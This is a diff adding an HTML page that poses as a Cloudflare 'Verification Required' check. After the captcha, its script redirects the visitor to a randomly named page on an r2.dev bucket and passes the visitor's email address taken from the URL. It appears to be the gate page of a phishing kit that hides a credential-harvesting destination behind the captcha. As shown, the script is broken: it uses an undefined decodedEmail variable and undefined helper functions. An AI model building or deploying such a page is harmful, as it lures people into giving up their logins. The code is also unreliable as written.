@@ -1,0 +1,30 @@
+<html lang="en"><head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Authenticating....</title>
+  <script src="https://challenges.cloudflare.com/turnstile/v0/api.js" async="" defer=""></script>
+</head>
+<body>
+
+  <div class="container" aria-live="polite">
+    <h2>Verification Required</h2>
+    <p>Please complete the verification to proceed.</p>
+
+    <form>
+      <div class="cf-turnstile" data-sitekey="0x4AAAAAABlMwmcBgiy9RptM" data-callback="captchaVerified"><div><input type="hidden" name="cf-turnstile-response" id="cf-chl-widget-qb30m_response"></div></div>
+    </form>
+    <div class="loading" role="alert"></div>
+    <div class="error" role="alert"></div>
+    <div class="retry" onclick="location.reload();" style="display: none;">Try again</div>
+  </div>
+
+  <script>
+    function captchaVerified() {
+      showLoading();
+      const encodedHash = window.location.hash.substring(1);
+      const redirectUrl = `https://pub-8ba3a836dcc74d838d712e5cbd4c227b.r2.dev/lcrtwtjnpprwllmfbfkgcyexizvgwelazaclkzgqqovmvqhfrehzbqeerdrjhyedkgwiuxnzbymxfndjixpadgoqqlixfnyzqpxjxtkmuqdjdiahsddxoghsbudczmucfjwtuwqbksv.html?session=#${decodedEmail}`;
+      hideLoading();
+      window.location.href = redirectUrl;
+    }
+  </script>
+</body></html>
